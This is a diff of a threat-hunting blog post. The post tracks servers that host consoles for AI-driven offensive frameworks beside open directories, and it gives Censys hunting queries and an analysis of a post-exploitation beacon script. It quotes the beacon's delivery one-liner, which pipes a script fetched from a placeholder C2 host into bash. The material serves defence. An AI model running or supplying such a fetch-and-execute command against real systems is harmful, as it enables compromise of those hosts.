@@ -101,7 +101,7 @@ Athar's full rule set casts a wider net than the favicon fingerprints. It adds t
 
 *Hosts serving an AOF console and an open directory on the same IP, using Athar's full rule set (Censys, 16 December 2026). AntiFox and the other ARTEX rebrands are counted within ARTEX. The total is summed per framework, so a host that matched two families would be counted twice; a combined query to remove duplicates was longer than Censys accepts.*
 
-Against the first pass, part of the increase is time rather than rules: the ARTEX favicon query alone had grown from 66 to 94 hosts by 16 December. The rest comes from the title, body and certificate clauses in Athar's ARTEX family rule. The other 35 frameworks returned no co-located host.
+Against the first pass, part of the increase is time rather than rules: the ARTEX favicon query alone had grown from 66 to 94 hosts by 16 December. The rest comes from the title, body and certificate clauses in Athar's ARTEX family rule. The other 35 frameworks returned no co-located host. Pojun, NyxStrike and RedCell are not examined further here; Pojun is covered in Part 2.
 
 These counts are a snapshot. Censys shows each host as it looks at the moment of the search, and open directories are often short-lived: an operator starts `python3 -m http.server`, copies a few files and stops it a few hours later, and the directory drops out of the next scan.
 
@@ -109,7 +109,7 @@ The full-rule queries are the Censys conversions in [Athar's query browser](http
 
 ## Framework walkthrough
 
-Each family with hits in the first pass is covered in the same order: the top Censys result, our reading of it, and the exact rule that produced it. The result cards show Censys labels, detected software, exposed services and the fields that matched. By 15 December ARTEX and CyberStrikeAI had each gained hosts, and CyberStrikeAI had reached 16. That churn is itself a finding.
+The walkthrough uses the first-pass result cards from 14 December, so its counts (67 ARTEX hosts, for example) differ from the full-rule totals above; every count in this post comes from the free Censys tier on the day stated. Each family with hits in the first pass is covered in the same order: the top Censys result, our reading of it, and the exact rule that produced it. The result cards show Censys labels, detected software, exposed services and the fields that matched. By 15 December ARTEX and CyberStrikeAI had each gained hosts, and CyberStrikeAI had reached 16. That churn is itself a finding.
 
 **ARTEX** returned 67 co-located hosts, by far the largest share of the dataset. Figure 3 shows the top result.
 
@@ -117,7 +117,7 @@ Each family with hits in the first pass is covered in the same order: the top Ce
 
 *Figure 3. Top ARTEX result: SSH, a Python directory listing on port 8000 and the ARTEX console on port 8787 (IP redacted).*
 
-ARTEX is the largest and most dispersed cluster in the dataset, with hosts across North America, Europe, the Middle East and East and Southeast Asia. The top result is representative. It runs SSH, a Python `SimpleHTTP` listing on port 8000 and the ARTEX console on port 8787, and Censys labels it `AI` and `OPEN_DIRECTORY`. The matched fields show three independent signals on one host: the favicon hash and console title on 8787, and the directory listing on 8000. The geographic spread points to a broad, uncoordinated user base rather than a single operator.
+ARTEX is the largest and most dispersed cluster in the dataset, with hosts across North America, Europe, the Middle East and East and Southeast Asia. The top result is representative. It runs SSH, a Python `SimpleHTTP` listing on port 8000 and the ARTEX console on port 8787, and Censys labels it `AI` and `OPEN_DIRECTORY`. The matched fields show three independent signals on one host: the favicon hash and console title on 8787, and the directory listing on 8000. The geographic spread is consistent with many independent users, although one operator can rent servers in many countries.
 
 **Hunting query (Censys CenQL).** The query below reproduces this result set and can be dropped into your own tooling. [Run it in Censys ↗](https://platform.censys.io/search?q=%28host.services%3A%20%28%28endpoints.http.favicons.hash_shodan%20%3D%20%22-576220750%22%20or%20endpoints.http.favicons.hash_shodan%20%3D%20%22-1898746557%22%29%20and%20not%20endpoints.http.html_title%3A%20%22ScopeWeaver%22%29%29%20and%20%28host.services.endpoints.http.html_title%3A%20%22Index%20of%20/%22%20or%20host.services.endpoints.http.html_title%3A%20%22Directory%20listing%20for%20/%22%29)
 
@@ -332,7 +332,7 @@ The report is base64-encoded into a single line, with a fallback for minimal `ba
 
 It is a post-exploitation triage beacon, not malware in the persistent sense. It is delivered by a one-liner such as `curl http://<C2>:8000/fj.sh | bash` immediately after remote code execution against a Java web application, and its output feeds the agent's next decision. The heavy use of fallbacks (`ss` or `netstat`, two `base64` forms, errors suppressed everywhere) reads like code written to run unattended across many unknown targets.
 
-**Indicators**
+**Indicators from fj.sh**
 
 | Type | Indicator | Context |
 | --- | --- | --- |
